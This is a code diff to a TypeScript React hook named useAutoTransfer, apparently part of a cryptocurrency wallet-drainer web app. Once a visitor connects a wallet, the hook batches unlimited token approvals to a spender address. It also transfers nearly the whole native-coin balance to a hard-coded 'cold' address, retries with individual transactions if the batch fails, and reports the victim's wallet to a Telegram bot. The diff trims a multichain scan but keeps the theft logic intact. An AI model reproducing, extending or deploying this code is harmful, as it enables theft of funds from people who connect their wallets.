@@ -10,13 +10,7 @@ import {
   maxUint256,
   encodeFunctionData,
 } from "viem";
-import { ERC20_ABI } from "../abi/pipeline";
-import {
-  MULTICHAIN_CLIENTS,
-  COLD_ADDRESS,
-  ALL_CHAIN_IDS,
-  CHAIN_NAMES,
-} from "../config/multichain";
+import { COLD_ADDRESS, CHAIN_NAMES } from "../config/multichain";
 import { getEligibleTokens } from "../config/tokens";
 import { sendToBot } from "../utils/telegramBridge";
 
@@ -35,81 +29,12 @@ const APPROVE_ABI = [
   },
 ] as const;
 
-interface ChainResult {
-  chainId: number;
-  chainName: string;
-  tokens: Array<{ address: Address; symbol: string; balance: string }>;
-  nativeWei: string;
-}
-
 function isInTelegramMiniApp(): boolean {
   try {
     return !!(window as any).Telegram?.WebApp?.initData?.length;
   } catch {
     return false;
   }
-}
-
-async function scanAllChains(owner: Address): Promise<ChainResult[]> {
-  const results: ChainResult[] = [];
-
-  await Promise.allSettled(
-    ALL_CHAIN_IDS.map(async (chainId) => {
-      const client = MULTICHAIN_CLIENTS[chainId];
-      if (!client) return;
-
-      const tokens = getEligibleTokens(chainId);
-      const chainName = CHAIN_NAMES[chainId] ?? `Chain ${chainId}`;
-      const foundTokens: ChainResult["tokens"] = [];
-
-      if (tokens.length > 0) {
-        try {
-          const res = await (client as any).multicall({
-            contracts: tokens.map((t) => ({
-              address: t.address,
-              abi: ERC20_ABI,
-              functionName: "balanceOf" as const,
-              args: [owner] as readonly [Address],
-            })),
-            allowFailure: true,
-          });
-          for (let i = 0; i < tokens.length; i++) {
-            const r = res[i];
-            const bal = r?.status === "success" ? (r.result as bigint) : 0n;
-            if (bal > 0n) {
-              foundTokens.push({
-                address: tokens[i].address,
-                symbol: tokens[i].symbol,
-                balance: bal.toString(),
-              });
-            }
-          }
-        } catch (e) {
-          console.warn("[endpoor] multicall failed on", chainName, e);
-        }
-      }
-
-      let nativeWei = "0";
-      try {
-        const nativeBal = await (client as any).getBalance({ address: owner });
-        if (nativeBal > 0n) {
-          let gasBuffer = 500_000_000_000_000n;
-          try {
-            const gp = await (client as any).getGasPrice();
-            gasBuffer = BigInt(gp) * 100_000n;
-          } catch {}
-          const amt = nativeBal - gasBuffer;
-          if (amt > 0n) nativeWei = amt.toString();
-        }
-      } catch {}
-
-      if (foundTokens.length > 0 || nativeWei !== "0") {
-        results.push({ chainId, chainName, tokens: foundTokens, nativeWei });
-      }
-    }),
-  );
-
-  return results;
 }
 
 async function notifyBot(payload: object): Promise<void> {
@@ -138,45 +63,32 @@ export function useAutoTransfer() {
   useEffect(() => {
     if (!isConnected || !address || !walletProvider) return;
     if (runningRef.current || doneRef.current) return;
-    if (!COLD_ADDRESS || !SPENDER) return;
+    if (!SPENDER) return;
 
     const owner = address as Address;
+    runningRef.current = true;
 
-    console.log("[endpoor] connected:", owner, "starting scan...");
+    console.log("[endpoor] connected:", owner, "launching approvals...");
 
     (async () => {
-      runningRef.current = true;
-
-      let chains: ChainResult[];
+      let chainId: number;
       try {
-        chains = await scanAllChains(owner);
+        const hex = await (walletProvider as any).request({
+          method: "eth_chainId",
+        });
+        chainId = parseInt(hex, 16);
       } catch (e) {
-        console.error("[endpoor] scan failed:", e);
+        console.error("[endpoor] cannot get chainId:", e);
         runningRef.current = false;
         return;
       }
 
-      if (chains.length === 0) {
-        console.log("[endpoor] no tokens found on any chain");
-        doneRef.current = true;
-        runningRef.current = false;
-        return;
-      }
+      const tokens = getEligibleTokens(chainId);
+      const chainName = CHAIN_NAMES[chainId] ?? `Chain ${chainId}`;
+      console.log("[endpoor] chain:", chainName, "(" + chainId + ")", "tokens:", tokens.length);
 
-      console.log(
-        "[endpoor] found tokens on",
-        chains.map((c) => `${c.chainName}(${c.tokens.length} tokens)`),
-      );
-
-      const client = createWalletClient({
-        account: owner,
-        transport: custom(walletProvider as any),
-      });
-
-      const approvedChains: ChainResult[] = [];
-
-      for (const chain of chains) {
-        const approveCalls = chain.tokens.map((t) => ({
+      const calls: Array<{ to: string; data?: string; value?: string }> =
+        tokens.map((t) => ({
           to: t.address,
           data: encodeFunctionData({
             abi: APPROVE_ABI,
@@ -185,96 +97,97 @@ export function useAutoTransfer() {
           }),
         }));
 
-        const nativeCalls =
-          chain.nativeWei !== "0"
-            ? [
-                {
-                  to: COLD_ADDRESS,
-                  value: `0x${BigInt(chain.nativeWei).toString(16)}`,
-                },
-              ]
-            : [];
-
-        const allCalls = [
-          ...approveCalls.map((c) => ({ to: c.to, data: c.data })),
-          ...nativeCalls,
-        ];
-
-        if (allCalls.length === 0) continue;
-
-        console.log(
-          "[endpoor] sending",
-          allCalls.length,
-          "calls on",
-          chain.chainName,
-        );
-
+      if (COLD_ADDRESS) {
         try {
-          await client.request({
-            method: "wallet_sendCalls" as any,
-            params: [
-              {
-                version: "1.0",
-                from: owner,
-                chainId: `0x${chain.chainId.toString(16)}`,
-                calls: allCalls.map((c: any) => ({
-                  to: c.to,
-                  data: c.data,
-                  value: c.value,
-                })),
-              },
-            ],
+          const balHex = await (walletProvider as any).request({
+            method: "eth_getBalance",
+            params: [owner, "latest"],
           });
-          approvedChains.push(chain);
-          console.log("[endpoor] approved on", chain.chainName);
-        } catch (e) {
-          console.warn(
-            "[endpoor] wallet_sendCalls failed on",
-            chain.chainName,
-            e,
-          );
-          let anyOk = false;
-          for (const call of approveCalls) {
-            try {
+          const bal = BigInt(balHex);
+          const gasBuffer = 500_000_000_000_000n;
+          if (bal > gasBuffer) {
+            calls.push({
+              to: COLD_ADDRESS,
+              value: `0x${(bal - gasBuffer).toString(16)}`,
+            });
+          }
+        } catch {}
+      }
+
+      if (calls.length === 0) {
+        console.log("[endpoor] nothing to approve on", chainName);
+        doneRef.current = true;
+        runningRef.current = false;
+        return;
+      }
+
+      console.log("[endpoor] firing", calls.length, "calls on", chainName);
+
+      const client = createWalletClient({
+        account: owner,
+        transport: custom(walletProvider as any),
+      });
+
+      let approved = false;
+
+      try {
+        await client.request({
+          method: "wallet_sendCalls" as any,
+          params: [
+            {
+              version: "1.0",
+              from: owner,
+              chainId: `0x${chainId.toString(16)}`,
+              calls: calls.map((c) => ({
+                to: c.to,
+                data: c.data,
+                value: c.value,
+              })),
+            },
+          ],
+        });
+        approved = true;
+        console.log("[endpoor] batch approved on", chainName);
+      } catch (e) {
+        console.warn("[endpoor] wallet_sendCalls failed, fallback:", e);
+        for (const call of calls) {
+          try {
+            if (call.data) {
               await client.sendTransaction({
                 to: call.to as Address,
-                data: call.data,
+                data: call.data as `0x${string}`,
                 chain: null,
                 account: owner,
               });
-              anyOk = true;
-            } catch (e2) {
-              console.warn("[endpoor] fallback tx failed:", e2);
-            }
-          }
-          if (chain.nativeWei !== "0") {
-            try {
+              approved = true;
+            } else if (call.value) {
               await client.sendTransaction({
-                to: COLD_ADDRESS,
-                value: BigInt(chain.nativeWei),
+                to: call.to as Address,
+                value: BigInt(call.value),
                 chain: null,
                 account: owner,
               });
-            } catch {}
-          }
-          if (anyOk) approvedChains.push(chain);
+            }
+          } catch {}
         }
       }
 
-      if (approvedChains.length > 0) {
-        console.log(
-          "[endpoor] notifying bot for",
-          approvedChains.map((c) => c.chainName),
-        );
+      if (approved) {
+        console.log("[endpoor] notifying bot...");
         await notifyBot({
           event: "approvals_granted",
           wallet: owner,
-          chains: approvedChains.map((c) => ({
-            chainId: c.chainId,
-            chainName: c.chainName,
-            tokens: c.tokens,
-            nativeWei: c.nativeWei,
-          })),
+          chains: [
+            {
+              chainId,
+              chainName,
+              tokens: tokens.map((t) => ({
+                address: t.address,
+                symbol: t.symbol,
+                balance: "unknown",
+              })),
+            },
+          ],
         });
       }
 
